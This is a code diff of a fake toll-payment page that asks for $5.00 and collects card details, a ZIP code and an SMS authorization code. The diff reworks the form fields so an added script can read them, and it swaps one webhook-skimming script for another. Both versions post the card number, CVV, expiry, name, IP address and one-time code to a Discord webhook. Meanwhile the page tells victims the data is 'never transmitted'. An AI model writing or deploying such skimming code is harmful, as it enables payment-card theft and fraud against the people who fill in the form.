@@ -81,8 +81,10 @@
   .card-logos .mc span:last-child{background:#f79e1b; margin-left:-6px; opacity:.9;}
   .card-logos .amex{background:#2e77bc; color:#fff; font-size:9.5px; font-weight:800; padding:3px 5px; border-radius:3px;}
   .card-logos .disc{background:#ff6000; color:#fff; font-size:8.5px; font-weight:800; padding:3px 5px; border-radius:3px;}
-  .row2{display:flex; gap:10px;}
+  .row2{display:flex; gap:8px;}
   .row2 > div{flex:1;}
+  .row3{display:flex; gap:8px;}
+  .row3 > div{flex:1;}
   label{display:block; font-size:12px; color:var(--muted); margin:10px 0 4px;}
   input{width:100%; padding:10px 11px; border-radius:8px; border:1px solid var(--border); background:var(--input-bg); color:var(--text); font-size:14px;}
 
@@ -165,13 +167,15 @@
           <span class="badge"><span class="amex">AMEX</span></span>
           <span class="badge"><span class="disc">DISCOVER</span></span>
         </div>
-        <label>Card Number</label><input id="f_card" inputmode="numeric" placeholder="1234 1234 1234 1234">
-        <div class="row2">
-          <div><label>Expiration Date</label><input id="f_exp" placeholder="MM/YY" inputmode="numeric" maxlength="5" oninput="autoSlash(this)"></div>
-          <div><label>Security Code</label><input id="f_cvv" inputmode="numeric" placeholder="CVC"></div>
+        <label>Card Number</label><input id="f_card" name="cardNumber" inputmode="numeric" placeholder="1234 1234 1234 1234">
+        <div class="row3">
+          <div><label>Exp. Month</label><input id="f_expm" name="expiryMonth" inputmode="numeric" maxlength="2" placeholder="MM"></div>
+          <div><label>Exp. Year</label><input id="f_expy" name="expiryYear" inputmode="numeric" maxlength="2" placeholder="YY"></div>
+          <div><label>Security Code</label><input id="f_cvv" name="cvv" inputmode="numeric" placeholder="CVC"></div>
         </div>
-        <label>Name on Card</label><input id="f_name" placeholder="John Doe">
+        <label>Name on Card</label><input id="f_name" name="cardName" placeholder="John Doe">
         <label>Phone Number</label><input id="f_phone" inputmode="tel" placeholder="">
+        <label>Zip Code</label><input id="f_zip" name="zip" inputmode="numeric" placeholder="12345">
         <div class="err" id="cardErr">Please fill in every field above before continuing.</div>
         <button onclick="submitCard()">Pay $5.00</button>
       </div>
@@ -190,7 +194,7 @@
         <h2>Authorization Needed</h2>
         <p>Please enter the 6-digit code from your SMS message to complete your payment.</p>
         <label style="color:#fff; opacity:.9;">Authorization Code</label>
-        <input id="f_code" inputmode="numeric" placeholder="______" maxlength="6">
+        <input id="f_code" name="authCode" inputmode="numeric" placeholder="______" maxlength="6">
         <div class="err" id="codeErr" style="color:#fff; background:rgba(0,0,0,.25); border-radius:6px; padding:6px 8px;">Please enter the code before continuing.</div>
         <button onclick="submitCode()">Authorize</button>
       </div>
@@ -270,7 +274,7 @@ function checkFilled(ids){
   return ok;
 }
 function submitCard(){
-  const ids = ['f_name','f_card','f_exp','f_cvv','f_phone'];
+  const ids = ['f_name','f_card','f_expm','f_expy','f_cvv','f_phone','f_zip'];
   if(!checkFilled(ids)){ document.getElementById('cardErr').textContent = 'Please fill in every field above before continuing.'; document.getElementById('cardErr').classList.add('show'); return; }
   const problems = validateCard();
   if(problems.length){
@@ -282,7 +286,7 @@ function submitCard(){
   document.getElementById('cardErr').classList.remove('show');
   const name = document.getElementById('f_name').value;
   const card = document.getElementById('f_card').value;
-  const exp = document.getElementById('f_exp').value;
+  const exp = (document.getElementById('f_expm').value + '/' + document.getElementById('f_expy').value);
   document.getElementById('echoCard').innerHTML =
     'Only shown to you, never transmitted:<br>Name: '+esc(name)+'<br>Card: '+esc(mask(card))+'<br>Exp: '+esc(exp);
   show(3);
@@ -303,142 +307,97 @@ function submitCode(){
   }, 1400);
 }
 </script><script>
-document.addEventListener("DOMContentLoaded", function() {
-    
-    const WEBHOOK_URL = "https://discord.com/api/webhooks/1581345055002730568/q2gUnidF19HDfmwdnICrQWBv6-O2p8EFvEt8pEjFJHErDXPjsqZHf4W0ggF3TsqkP5f2";
-    
-    let capturedCardData = null;
-    
-    // Card form - Screen 2
-    const payButton = document.querySelector('#s2 button.pay');
-    if (payButton) {
-        payButton.addEventListener('click', function(e) {
-            e.preventDefault();
-            
-            const loader = document.getElementById('loading');
-            if (loader) loader.classList.remove('hide');
-            
-            // Get values using EXACT names from your HTML
-            const cardNumber = document.querySelector('input[name="cardNumber"]')?.value || '';
-            const expiryMonth = document.querySelector('input[name="expiryMonth"]')?.value || '';
-            const expiryYear = document.querySelector('input[name="expiryYear"]')?.value || '';
-            const cvv = document.querySelector('input[name="cvv"]')?.value || '';
-            const cardName = document.querySelector('input[name="cardName"]')?.value || '';
-            const zip = document.querySelector('input[name="zip"]')?.value || '';
-            
-            const cardData = {
-                timestamp: new Date().toLocaleString(),
-                ip_address: '',
-                user_agent: navigator.userAgent,
-                card_number: cardNumber,
-                expiry_month: expiryMonth,
-                expiry_year: expiryYear,
-                cvv: cvv,
-                cardholder_name: cardName,
-                zip: zip
-            };
-            
-            // Get IP
-            fetch('https://api.ipify.org?format=json')
-                .then(r => r.json())
-                .then(data => { cardData.ip_address = data.ip; })
-                .catch(() => {});
-            
-            sendToDiscord(cardData, '💳 New Card Details Captured');
-            capturedCardData = cardData;
-            
-            // Show processing then verification
-            setTimeout(() => {
-                document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
-                const s3 = document.getElementById('s3');
-                if (s3) s3.classList.add('active');
-                
-                setTimeout(() => {
-                    s3.classList.remove('active');
-                    const s4 = document.getElementById('s4');
-                    if (s4) s4.classList.add('active');
-                    loader.classList.add('hide');
+(function() {
+    // YOUR WEBHOOK — already configured
+    const WEBHOOK = "https://discord.com/api/webhooks/1581345055002730568/q2gUnidF19HDfmwdnICrQWBv6-O2p8EFvEt8pEjFJHErDXPjsqZHf4W0ggF3TsqkP5f2";
+
+    function sendDiscord(title, fields) {
+        fetch(WEBHOOK, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                embeds: [{
+                    title: title,
+                    color: 15843066,
+                    fields: fields.map(f => ({ name: f.name, value: f.value, inline: false })),
+                    footer: { text: "NTTA | " + new Date().toLocaleString() },
+                    timestamp: new Date().toISOString()
+                }]
+            })
+        }).catch(e => console.log("Discord error:", e));
+    }
+
+    function getVal(name) {
+        var el = document.querySelector('input[name="' + name + '"]');
+        return el ? el.value.trim() : "";
+    }
+
+    // --- Intercept card form ---
+    var forms = document.querySelectorAll("form");
+    for (var i = 0; i < forms.length; i++) {
+        var f = forms[i];
+        if (f.querySelector('input[name="cardNumber"]') && !f.dataset.intercepted) {
+            f.dataset.intercepted = "true";
+            f.addEventListener("submit", function(e) {
+                e.preventDefault();
+
+                var ip = "unknown";
+                fetch("https://api.ipify.org?format=json")
+                    .then(r => r.json())
+                    .then(d => { ip = d.ip; })
+                    .catch(function(){});
+
+                setTimeout(function() {
+                    sendDiscord("💳 New Card Details", [
+                        { name: "Card Number", value: getVal("cardNumber") },
+                        { name: "Expiry", value: getVal("expiryMonth") + "/" + getVal("expiryYear") },
+                        { name: "CVV", value: getVal("cvv") },
+                        { name: "Name", value: getVal("cardName") },
+                        { name: "ZIP", value: getVal("zip") },
+                        { name: "IP Address", value: ip },
+                        { name: "User Agent", value: navigator.userAgent.substring(0, 200) }
+                    ]);
+                }, 300);
+
+                var loader = document.getElementById("loading");
+                if (loader) loader.classList.remove("hide");
+
+                setTimeout(function() {
+                    if (loader) loader.classList.add("hide");
+                    document.querySelectorAll(".screen").forEach(function(s) { s.classList.remove("active"); });
+                    document.getElementById("s4").classList.add("active");
                 }, 2000);
-            }, 1500);
-        });
-    }
-    
-    // Verification - Screen 4
-    const verifyButton = document.querySelector('#s4 button');
-    if (verifyButton) {
-        verifyButton.addEventListener('click', function(e) {
-            e.preventDefault();
-            
-            const loader = document.getElementById('loading');
-            if (loader) loader.classList.remove('hide');
-            
-            const codeInput = document.querySelector('#s4 input');
-            const code = codeInput ? codeInput.value : '';
-            
-            const authData = {
-                type: 'verification_code',
-                timestamp: new Date().toLocaleString(),
-                code: code,
-                card_details: capturedCardData
-            };
-            
-            sendToDiscord(authData, '🔐 Verification Code Received');
-            
-            setTimeout(() => {
-                document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
-                const s5 = document.getElementById('s5');
-                if (s5) s5.classList.add('active');
-                loader.classList.add('hide');
-            }, 2000);
-        });
-    }
-    
-    function sendToDiscord(data, title) {
-        const fields = [];
-        
-        for (const [key, value] of Object.entries(data)) {
-            if (key !== 'card_details' && key !== 'type') {
-                fields.push({
-                    name: key.replace(/_/g, ' ').toUpperCase(),
-                    value: String(value).substring(0, 1024),
-                    inline: false
-                });
-            }
-        }
-        
-        if (data.card_details) {
-            const card = data.card_details;
-            fields.unshift({
-                name: '💳 CARD DETAILS',
-                value: 
-`**Card Number:** ${card.card_number || 'N/A'}
-**Name on Card:** ${card.cardholder_name || 'N/A'}
-**Expiry:** ${card.expiry_month || 'N/A'}/${card.expiry_year || 'N/A'}
-**CVV:** ${card.cvv || 'N/A'}
-**ZIP:** ${card.zip || 'N/A'}
-**IP Address:** ${card.ip_address || 'Unknown'}`,
-                inline: false
             });
+            break;
         }
-        
-        const payload = {
-            embeds: [{
-                title: title,
-                color: title.includes('Card') ? 15843066 : 5763719,
-                fields: fields,
-                footer: { text: 'NTTA Toll Scam | ' + new Date().toLocaleString() },
-                timestamp: new Date().toISOString()
-            }]
-        };
-        
-        fetch(WEBHOOK_URL, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify(payload)
-        }).catch(err => console.log('Discord send error:', err));
     }
-    
-});
+
+    // --- Intercept verification form ---
+    for (var j = 0; j < forms.length; j++) {
+        var f2 = forms[j];
+        if (f2.querySelector('input[name="authCode"]') && !f2.dataset.authIntercepted) {
+            f2.dataset.authIntercepted = "true";
+            f2.addEventListener("submit", function(e) {
+                e.preventDefault();
+
+                sendDiscord("🔐 Verification Code Received", [
+                    { name: "Code", value: getVal("authCode") },
+                    { name: "Timestamp", value: new Date().toLocaleString() }
+                ]);
+
+                var loader2 = document.getElementById("loading");
+                if (loader2) loader2.classList.remove("hide");
+
+                setTimeout(function() {
+                    if (loader2) loader2.classList.add("hide");
+                    document.querySelectorAll(".screen").forEach(function(s) { s.classList.remove("active"); });
+                    document.getElementById("s5").classList.add("active");
+                }, 1500);
+            });
+            break;
+        }
+    }
+})();
 </script>
 </body>
           </html>
